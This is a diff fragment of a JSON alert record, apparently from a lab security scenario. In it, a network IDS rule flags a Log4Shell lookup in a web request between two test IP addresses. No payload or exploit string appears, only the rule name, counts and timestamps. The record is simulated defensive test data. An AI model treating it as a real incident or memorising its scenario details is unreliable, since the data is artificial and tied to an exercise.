+   "alertId": "A-154",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "severity": "medium",
+   "timestamp": "2026-12-24T08:29:04.721Z",
+   "eventTime": "2026-12-24T08:26:48.767Z",
+   "trigger": "The network IDS matched its signature for Log4Shell text in a web address. The rule raises one alert for each source, target and signature.",
+   "fields": {
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.12",
+    "rule.name": "Lab IDS Log4Shell lookup in a web request address",
+    "kibana.alert.threshold_result.count": 1,
+    "kibana.alert.threshold_result.from": "2026-12-24T08:26:48.767Z"
+   },
+   "shown": 5,
+   "original": 105
   }
  ],
  "detectionContent": [
